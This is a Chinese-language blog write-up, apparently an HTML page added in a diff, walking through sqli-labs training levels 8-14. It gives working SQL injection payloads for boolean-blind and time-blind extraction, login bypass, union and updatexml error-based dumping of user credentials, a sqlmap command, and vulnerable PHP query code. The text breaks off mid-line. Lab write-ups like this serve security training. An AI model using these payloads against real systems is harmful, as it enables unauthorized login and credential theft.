@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+
+
+<html lang="zh-CN">
+  
+
+    <head>
+      <meta charset="utf-8" />
+        
+      <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1, maximum-scale=1"
+      />
+      <title>sqli-labs靶场 Less 8-14 |  FENWU&#39;S BLOG</title>
+  <meta name="generator" content="hexo-theme-ayeria">
+      
+      <link rel="icon" type="image/svg+xml" href="/favicon.svg" />
+      
+      <link rel="preconnect" href="https://fonts.font.im" crossorigin />
+      <link rel="preconnect" href="https://fonts.gstatic.font.im" crossorigin />
+      <link rel="stylesheet" href="https://fonts.font.im/css2?family=Noto+Serif+SC:wght@400;700&family=Noto+Sans+SC:wght@300;400&display=swap" />
+      
+<link rel="stylesheet" href="/dist/main.css">
+
+      
+<link rel="stylesheet" href="/css/fonts/remixicon.css">
+
+      
+<link rel="stylesheet" href="/css/ayeria-layout.css">
+
+      
+<link rel="stylesheet" href="/css/custom.css">
+
+      
+      <script src="https://cdn.staticfile.org/pace/1.2.4/pace.min.js"></script>
+       
+ 
+
+      
+
+      <!-- mermaid -->
+      
+      <script src="https://cdn.staticfile.org/mermaid/8.14.0/mermaid.min.js"></script>
+      
+      
+    </head>
+
+
+<body class="darkmode">
+  <script>
+    if (localStorage.getItem('darkmode') === '0') {
+      document.body.classList.remove('darkmode');
+    }
+  </script>
+  <div id="app">
+    
+    
+    <main class="content on">
+      <section class="outer">
+  <article
+  id="post-sqli-labs靶场-Less8-14"
+  class="article article-type-post"
+  itemscope
+  itemprop="blogPost"
+  data-scroll-reveal
+>
+  <div class="article-inner">
+    
+    <header class="article-header">
+       
+<h1 class="article-title sea-center" style="border-left:0" itemprop="name">
+  sqli-labs靶场 Less 8-14
+</h1>
+ 
+
+      
+    </header>
+    
+
+    
+    <div class="article-meta">
+      <a href="/2026/12/06/sqli-labs%E9%9D%B6%E5%9C%BA-Less8-14/" class="article-date">
+  <time datetime="2026-12-06T12:00:00.000Z" itemprop="datePublished">2026-12-06</time>
+</a>
+      
+  <div class="article-category">
+    <a class="article-category-link" href="/categories/%E9%9D%B6%E5%9C%BA/">靶场</a>
+  </div>
+
+      
+        
+<div class="word_count">
+    <span class="post-time">
+        <span class="post-meta-item-icon">
+            <i class="ri-quill-pen-line"></i>
+            <span class="post-meta-item-text"> 字数统计:</span>
+            <span class="post-count">3.5k</span>
+        </span>
+    </span>
+
+    <span class="post-time">
+        &nbsp; | &nbsp;
+        <span class="post-meta-item-icon">
+            <i class="ri-book-open-line"></i>
+            <span class="post-meta-item-text"> 阅读时长≈</span>
+            <span class="post-count">15 分钟</span>
+        </span>
+    </span>
+</div>
+
+      
+    </div>
+    
+
+    
+      
+    <div class="tocbot"></div>
+
+
+
+
+
+    
+
+    
+    <div class="article-entry" itemprop="articleBody">
+      
+      
+
+
+      
+        <h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>&emsp;&emsp;上一篇讲了 Less 5-7：页面不显示数据了，我们学会了用布尔盲注一位一位”问”出数据，还顺手用 <code>into outfile</code> 往服务器写了文件。这一篇继续往下走，Less 8-14 可以分成两组：</p>
+<ul>
+<li><strong>Less 8-10：</strong> 还是 URL 里的 <code>id</code> 参数注入，但页面越来越”沉默”。Less 8 连报错都不打印了；Less 9、10 干脆真假都一个页面，逼我们用上最笨也最万能的时间盲注。<br>&emsp;</li>
+<li><strong>Less 11-14：</strong> 场景从地址栏搬到了登录表单，注入点从 <code>id</code> 变成了 <code>uname</code>，提交方式从 GET 变成了 POST，闭合符号也在变化。</li>
+</ul>
+<span id="more"></span>
+
+<h1 id="Less-8（布尔盲注·沉默版）"><a href="#Less-8（布尔盲注·沉默版）" class="headerlink" title="Less 8（布尔盲注·沉默版）"></a>Less 8（布尔盲注·沉默版）</h1><h2 id="一、和-Less-5-比，差在哪？"><a href="#一、和-Less-5-比，差在哪？" class="headerlink" title="一、和 Less 5 比，差在哪？"></a>一、和 Less 5 比，差在哪？</h2><p>&emsp;&emsp;打开第八关，地址栏加上 <code>?id=1</code>：</p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/8.1.png" alt="Less8"></p>
+<p>&emsp;&emsp;页面还是那句熟悉的 <code>You are in...........</code>，但后端代码和第五关有一个关键区别：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">if</span> (<span class="variable">$row</span>) &#123; <span class="keyword">echo</span> <span class="string">&quot;You are in...........&quot;</span>; &#125;</span><br><span class="line"><span class="keyword">else</span>      &#123; <span class="comment">/* 什么都不做 */</span> &#125;</span><br></pre></td></tr></table></figure>
+
+<p>&emsp;&emsp;<strong>else 分支是空的，连 <code>mysql_error()</code> 都不打印了。</strong> 这意味着：</p>
+<ul>
+<li><strong>页面只剩”有回显”和”纯空白”两种状态，布尔盲注完全不受影响；</strong></li>
+<li>但<strong>报错注入在这一关彻底失效</strong>——数据库报错了你根本看不到，<code>updatexml()</code> 那一套带不出任何数据。</li>
+</ul>
+<p>&emsp;&emsp;所以这一关的标题可以叫”布尔盲注·沉默版”：它就是把 Less 5 的退路（报错注入）给堵死了。</p>
+<h2 id="二、确认闭合方式"><a href="#二、确认闭合方式" class="headerlink" title="二、确认闭合方式"></a>二、确认闭合方式</h2><p>&emsp;&emsp;老办法，一真一假两次请求：</p>
+<ul>
+<li><code>?id=1&#39; and 1=1 -- aaa</code> —— 页面回显 <code>You are in...........</code></li>
+<li><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br><span class="line">129</span><br><span class="line">130</span><br><span class="line">131</span><br><span class="line">132</span><br><span class="line">133</span><br><span class="line">134</span><br><span class="line">135</span><br><span class="line">136</span><br><span class="line">137</span><br><span class="line">138</span><br><span class="line">139</span><br><span class="line">140</span><br><span class="line">141</span><br><span class="line">142</span><br><span class="line">143</span><br><span class="line">144</span><br><span class="line">145</span><br><span class="line">146</span><br><span class="line">147</span><br><span class="line">148</span><br><span class="line">149</span><br><span class="line">150</span><br><span class="line">151</span><br><span class="line">152</span><br><span class="line">153</span><br><span class="line">154</span><br><span class="line">155</span><br><span class="line">156</span><br><span class="line">157</span><br><span class="line">158</span><br><span class="line">159</span><br><span class="line">160</span><br><span class="line">161</span><br><span class="line">162</span><br><span class="line">163</span><br><span class="line">164</span><br><span class="line">165</span><br><span class="line">166</span><br><span class="line">167</span><br><span class="line">168</span><br><span class="line">169</span><br><span class="line">170</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&#x27; and 1=1 -- aaa](./images/ctf/sqlilabs/8.2.png)</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&#x27; and 1=2 -- aaa](./images/ctf/sqlilabs/8.3.png)</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;一有一无，说明是**单引号闭合的字符型注入**，并且 payload 确实被执行了。</span><br><span class="line"></span><br><span class="line">- 注：反向验证，输入 ```?id=1&quot; and 1=1 -- aaa``` 发现页面空白（双引号破坏了语法且没有报错输出），可以确认不是双引号闭合。</span><br><span class="line"></span><br><span class="line">## 三、按顺序把数据库问出来</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;流程和 Less 5 一模一样：**先问长度，再用 ```ascii``` + ```substr``` 逐位问字符，顺序是库名 → 表名 → 列名 → 数据。**</span><br><span class="line"></span><br><span class="line">### 第一步：查库名长度</span><br><span class="line"></span><br><span class="line">```?id=1&#x27; and length(database())=8 -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;有回显，说明库名长度是 8。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&#x27; and length(database())=8 -- aaa](./images/ctf/sqlilabs/8.4.png)</span><br><span class="line"></span><br><span class="line">### 第二步：逐字符查库名</span><br><span class="line"></span><br><span class="line">```?id=1&#x27; and ascii(substr(database(),1,1))&gt;100 -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;有回显，说明第一位字符的 ASCII 码大于 100，继续二分：```&gt;115``` 不回显、```&gt;108``` 回显…… 七次左右锁定一个字符 ```s```。八位全部问完，拼出 ```security```。</span><br><span class="line"></span><br><span class="line">- 注：手工测几个字符体验原理即可，真要跑完整个库，建议写脚本（Python ```requests``` 或直接用 sqlmap），否则一个个字符测试，手会断。</span><br><span class="line"></span><br><span class="line">### 第三步：查表名</span><br><span class="line"></span><br><span class="line">- **第一个表的长度：**```?id=1&#x27; and (select length(table_name) from information_schema.tables where table_schema=database() limit 0,1)=6 -- aaa```</span><br><span class="line">&amp;emsp;</span><br><span class="line"></span><br><span class="line">- **第一个表的首字符：**```?id=1&#x27; and ascii(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1))=101 -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;```limit 0,1``` 取第一行，改成 ```limit 1,1``` 取第二行，逐行逐字符把 ```emails```、```referers```、```uagents```、```users``` 四张表问出来。</span><br><span class="line"></span><br><span class="line">### 第四步：查列名与数据</span><br><span class="line"></span><br><span class="line">- **查列名长度：**```?id=1&#x27; and (select length(column_name) from information_schema.columns where table_schema=database() and table_name=&#x27;users&#x27; limit 0,1)=2 -- aaa```</span><br><span class="line">&amp;emsp;</span><br><span class="line">- **判断列名的第一个字符：**```?id=1&#x27; and ascii(substr((select column_name from information_schema.columns where table_schema=&#x27;security&#x27; and table_name=&#x27;users&#x27; limit 0,1),1,1))=105 -- aaa```</span><br><span class="line">&amp;emsp;</span><br><span class="line">- **查第一个数据长度：**```?id=1&#x27; and (select length(username) from users limit 0,1)=4 -- aaa```</span><br><span class="line">&amp;emsp;</span><br><span class="line">- **判断第一个数据的字符：**```?id=1&#x27; and ascii(substr((select username from users limit 0,1),1,1))=68 -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;长度对了再逐字符问，最终拿到第一条用户名 ```Dumb```、密码 ```Dumb```，和前面关卡互相印证。</span><br><span class="line"></span><br><span class="line">## 四、为什么这一关没有报错注入？</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;**报错注入的前提是后端把 ```mysql_error()``` 打印到页面上**。Less 8 的 else 分支什么都不输出，```updatexml()``` 触发的报错只存在于数据库内部，页面拿不到，自然带不出数据。</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line"></span><br><span class="line"># Less 9（时间盲注）</span><br><span class="line"></span><br><span class="line">## 一、页面彻底&quot;躺平&quot;了</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;第九关不管输入 ```?id=1&#x27; and 1=1 -- aaa``` 还是 ```?id=1&#x27; and 1=2 -- aaa```，页面都是同一句 ```You are in...........```，没有第二种状态。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&#x27; and 1=1 -- aaa](./images/ctf/sqlilabs/9.1.png)</span><br><span class="line">&amp;emsp;</span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&#x27; and 1=2 -- aaa](./images/ctf/sqlilabs/9.2.png)</span><br><span class="line">&amp;emsp;</span><br><span class="line">&amp;emsp;&amp;emsp;布尔盲注的根基没了。只剩最后一条路：**时间盲注**。</span><br><span class="line"></span><br><span class="line">## 二、思路：让数据库用秒数回答</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;核心函数是 ```if(条件, sleep(秒数), 0)```：条件成立会让数据库延迟几秒再返回，不成立则会立刻返回。**页面内容看不出真假，但响应时间看得出。**</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;先验证闭合方式和漏洞存在：</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;```?id=1&#x27; and sleep(3) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;页面明显卡了三秒才返回（浏览器标签页会一直转圈），说明 ```sleep()``` 被执行了，且闭合是单引号字符型。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;按 F12 打开开发者工具，本地环境正常响应一般几十毫秒，但在 网络 一栏可以清楚看到页面延迟了 3 秒</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&#x27; and sleep(3) -- aaa](./images/ctf/sqlilabs/9.3.png)</span><br><span class="line"></span><br><span class="line">## 三、按顺序问数据库</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;问题还是那些问题，只是把 ```and 条件``` 换成 ```and if(条件, sleep(3), 0)```：</span><br><span class="line"></span><br><span class="line">### 库名长度</span><br><span class="line"></span><br><span class="line">```?id=1&#x27; and if(length(database())=8,sleep(3),0) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;卡了三秒，说明长度是 8。猜错（比如改成 9）时页面秒回。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![数据库长度改成 9 的情况](./images/ctf/sqlilabs/9.4.png)</span><br><span class="line"></span><br><span class="line">### 库名逐字符</span><br><span class="line"></span><br><span class="line">```?id=1&#x27; and if(ascii(substr(database(),1,1))&gt;100,sleep(3),0) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;卡 3 秒说明条件成立，继续二分，最终逐位问出 ```security```。</span><br><span class="line"></span><br><span class="line">### 表名、列名、数据</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;套同样的壳：</span><br><span class="line"></span><br><span class="line">- **第一个表的长度：**```?id=1&#x27; and if((select length(table_name) from information_schema.tables where table_schema=database() limit 0,1)=6,sleep(3),0) -- aaa```</span><br><span class="line">&amp;emsp;&amp;emsp;</span><br><span class="line">- **第一个表的字符：**```?id=1&#x27; and if(ascii(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1,1))=101,sleep(3),1) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;</span><br><span class="line"></span><br><span class="line">- **第一个列的长度：**```?id=1&#x27; and if(length((select column_name from information_schema.columns where table_name=&#x27;users&#x27; and table_schema=database() limit 0,1))=2,sleep(5),1) -- aaa```</span><br><span class="line">&amp;emsp;&amp;emsp;</span><br><span class="line">- **第一个列的字符：**```?id=1&#x27; and if(ascii(substr((select column_name from information_schema.columns where table_name=&#x27;users&#x27; and table_schema=database() limit 0,1),1,1))=105,sleep(5),1) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;</span><br><span class="line"></span><br><span class="line">- **第一个数据的长度：**```?id=1&#x27; and if(length((select username from users limit 0,1))=4,sleep(5),1) -- aaa```</span><br><span class="line">&amp;emsp;&amp;emsp;</span><br><span class="line">- **第一个数据的字符：**```?id=1&#x27; and if(ascii(substr((select username from users limit 0,1),1,1))=68,sleep(5),1) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;**手工跑一遍感受原理就够了**——每个字符要二分七次、每次真条件都要等三秒，纯手点效率低得可怕，而且眼睛都看花了。这一关真正的&quot;标准答案&quot;是用 sqlmap 去跑：</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;**sqlmap：**```-u &quot;http://sqlilabs:8088/Less-9/?id=1&quot; --technique=T --dbms=mysql -D security -T users --dump```</span><br><span class="line">&amp;emsp;</span><br><span class="line">| 参数 | 作用 |</span><br><span class="line">| --- | --- |</span><br><span class="line">| ```-u``` | 指定目标URL |</span><br><span class="line">| ```--technique=T``` | 指定只用时间盲注 |</span><br><span class="line">| ```--dbms``` | 指定目标数据库的类型（如 MySQL、Oracle）|</span><br><span class="line">| ```-D``` | 指定数据库名 |</span><br><span class="line">| ```-T``` | 指定表名 |</span><br><span class="line">| ```--dump``` | 导出数据 |</span><br><span class="line"></span><br><span class="line">&amp;emsp;</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![ sqlmap 跑出了 users 表的内容](./images/ctf/sqlilabs/9.5.png)</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line"></span><br><span class="line"># Less 10（时间盲注，双引号版）</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;第十关是第九关的兄弟，**唯一区别是后端用双引号闭合。** 验证方法：</span><br><span class="line"></span><br><span class="line">```?id=1&quot; and sleep(3) -- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;页面卡三秒，说明双引号闭合成立。之后把第九关所有 payload 里的 ```&#x27;``` 换成 ```&quot;``` 即可，思路一字不改：</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![?id=1&quot; and if(length(database())=8,sleep(3),0) -- aaa](./images/ctf/sqlilabs/10.png)</span><br><span class="line"></span><br><span class="line">- 注：Less 8-10 这三关放在一起——Less 8 堵死了报错注入，Less 9 堵死了布尔盲注，Less 10 再换个闭合符号复习一遍。靶场的设计意图就是让你把&quot;退路一条条被堵死后还剩什么&quot;想清楚。</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line"></span><br><span class="line"># Less 11（POST 注入，登录绕过）</span><br><span class="line"></span><br><span class="line">## 一、注入点变了</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;第十一关开始，页面变成了一个登录表单：```Username``` + ```Password``` + ```Submit```。注入点不再在地址栏的 ```id```，而在**表单参数 ```uname``` 里**，提交方式也从 GET 变成了 POST。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![Less11](./images/ctf/sqlilabs/11.1.png)</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;地址栏 payload 失效了，怎么测试？两个办法：</span><br><span class="line"></span><br><span class="line">- **直接在表单里填。** 输入框里写 payload 一样能注入，最简单直观。</span><br><span class="line">- **用 Burp Suite 抓包改包。** 拦截登录请求，在 ```uname``` 参数里写 payload 再转发，更接近实战姿势。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;后端 SQL 长这样：</span><br><span class="line"></span><br><span class="line">```php</span><br><span class="line">$sql = &quot;SELECT * FROM users WHERE username=&#x27;$uname&#x27; AND password=&#x27;$passwd&#x27;&quot;;</span><br></pre></td></tr></table></figure></li>
+</ul>
+<h2 id="二、登录绕过：注释掉密码校验"><a href="#二、登录绕过：注释掉密码校验" class="headerlink" title="二、登录绕过：注释掉密码校验"></a>二、登录绕过：注释掉密码校验</h2><p>&emsp;&emsp;在用户名里填：</p>
+<p>&emsp;&emsp;<code>admin&#39;-- aaa</code></p>
+<p>&emsp;&emsp;密码随便填（比如 <code>123</code>）。拼进 SQL 后变成：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="operator">*</span> <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username<span class="operator">=</span><span class="string">&#x27;admin&#x27;</span><span class="comment">-- aaa&#x27; AND password=&#x27;123&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>&emsp;&emsp;<code>--</code> 把后面的 <code>AND password=...</code> <strong>整段注释掉了</strong>，密码校验形同虚设，直接以 <code>admin</code> 身份登录成功。</p>
+<p>&emsp;&emsp;<img src="/./images/ctf/sqlilabs/11.2.png" alt="admin&#39;-- aaa"></p>
+<h2 id="三、联合查询注入"><a href="#三、联合查询注入" class="headerlink" title="三、联合查询注入"></a>三、联合查询注入</h2><p>&emsp;&emsp;<strong>登录成功后页面会回显用户名和密码，说明有回显位</strong>，<code>union select</code> 可以直接用。先用 <code>order by</code> 探列数：</p>
+<ul>
+<li><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;然后报错打法拿数据（payload 写在 ```uname``` 里，```passwd``` 随便填）：</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;```0&#x27; union select 1,database()-- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![0&#x27; union select 1,database()-- aaa](./images/ctf/sqlilabs/11.3.png)</span><br><span class="line"></span><br><span class="line">- 用户名故意写成 ```0&#x27;``` 这种查不到的东西，保证页面只显示 union 的结果。接着按老顺序：</span><br><span class="line">&amp;emsp;</span><br><span class="line">- 表名：```0&#x27; union select 1,group_concat(table_name) from information_schema.tables where table_schema=database()-- aaa```</span><br><span class="line">- 列名：```0&#x27; union select 1,group_concat(column_name) from information_schema.columns where table_name=&#x27;users&#x27;-- aaa```</span><br><span class="line">- 数据：```0&#x27; union select group_concat(username),group_concat(password) from users-- aaa```</span><br><span class="line">&amp;emsp;</span><br><span class="line">&amp;emsp;&amp;emsp;![查出表名](./images/ctf/sqlilabs/11.4.png)</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line"></span><br><span class="line"># Less 12（POST 注入， ```&quot;)``` 闭合）</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;第十二关的后端 SQL 是：</span><br><span class="line"></span><br><span class="line">```php</span><br><span class="line">$sql = &quot;SELECT * FROM users WHERE username=(\&quot;$uname\&quot;) AND password=(\&quot;$passwd\&quot;)&quot;;</span><br></pre></td></tr></table></figure></li>
+</ul>
+<p>&emsp;&emsp;闭合符号是 <code>&quot;)</code>。先验证：在 <code>uname</code> 里分别填</p>
+<ul>
+<li><figure class="highlight plaintext"><figcaption><span>and 1</span></figcaption><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line">- ```admin&quot;) and 1=2-- aaa``` —— 回显失败信息</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;一真一假，确认闭合。之后就是套 Less 11 的流程，**只需把所有 payload 前缀从 ```&#x27;``` 换成 ```&quot;)```：**</span><br><span class="line"></span><br><span class="line">- 探列数：```admin&quot;) order by 2-- aaa``` 正常，```order by 3``` 报错 → 两列</span><br><span class="line">- 库名：```0&quot;) union select 1,database()-- aaa```</span><br><span class="line">- 数据：```0&quot;) union select group_concat(username),group_concat(password) from users-- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![0&quot;) union select 1,database()-- aaa](./images/ctf/sqlilabs/11.4.png)</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line"></span><br><span class="line"># Less 13（POST 注入， ```&#x27;)``` 闭合 + 布尔/报错注入）</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;第十三关的后端 SQL：</span><br><span class="line"></span><br><span class="line">```php</span><br><span class="line">$sql = &quot;SELECT * FROM users WHERE username=(&#x27;$uname&#x27;) AND password=(&#x27;$passwd&#x27;)&quot;;</span><br></pre></td></tr></table></figure></li>
+</ul>
+<p>&emsp;&emsp;闭合符号是 <code>&#39;)</code>。这一关登录成功后<strong>只显示一张图片，不回显用户名密码</strong>——没有回显位，<code>union select</code> 用不上了。但它和 Less 5 一样会打印 <code>mysql_error()</code>，所以两条路都通：</p>
+<h2 id="路线一：布尔盲注"><a href="#路线一：布尔盲注" class="headerlink" title="路线一：布尔盲注"></a>路线一：布尔盲注</h2><ul>
+<li><figure class="highlight plaintext"><figcaption><span>and 1</span></figcaption><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br></pre></td><td class="code"><pre><span class="line">- ```admin&#x27;) and 1=2-- aaa``` —— 页面显示失败信息</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![admin&#x27;) and 1=1-- aaa](./images/ctf/sqlilabs/13.1.png)</span><br><span class="line">&amp;emsp;</span><br><span class="line">&amp;emsp;&amp;emsp;![admin&#x27;) and 1=2-- aaa](./images/ctf/sqlilabs/13.2.png)</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;之后照 Less 5 的模板问：</span><br><span class="line"></span><br><span class="line">- 数据库长度：```1&#x27;) and length(database())=8-- aaa```</span><br><span class="line">- 逐字符：```1&#x27;) and ascii(substr(database(),1,1))&gt;100-- aaa```</span><br><span class="line"></span><br><span class="line">## 路线二：报错注入（推荐）</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;有报错输出，```updatexml()``` 一步到位，比盲注快得多：</span><br><span class="line"></span><br><span class="line">```1&#x27;) and updatexml(1,concat(0x7e,(select database()),0x7e),1)-- aaa```</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;页面回显 ```XPATH syntax error: &#x27;~security~&#x27;```。</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;![报错注入](./images/ctf/sqlilabs/13.3.png)</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;继续取数据：</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;```1&#x27;) and updatexml(1,concat(0x7e,(select group_concat(username,0x3a,password) from users),0x7e),1)-- aaa```</span><br><span class="line"></span><br><span class="line">- **&amp;#x26a0; 注意：** ```updatexml``` 报错信息有长度上限（约 32 字符），长结果要用 ```substr()``` 分段取，比如先 ```concat(0x7e,substr((...),1,30))``` ，再 ```substr(...,31,30)``` 接力。</span><br><span class="line"></span><br><span class="line">---</span><br><span class="line"></span><br><span class="line"># Less 14（POST 注入，双引号闭合 + 报错注入）</span><br><span class="line"></span><br><span class="line">&amp;emsp;&amp;emsp;第十四关的后端 SQL：</span><br><span class="line"></span><br><span class="line">```php</span><br><span class="line">$sql = &quot;SELECT * FROM users WHERE username=\&quot;$uname\&quot; AND 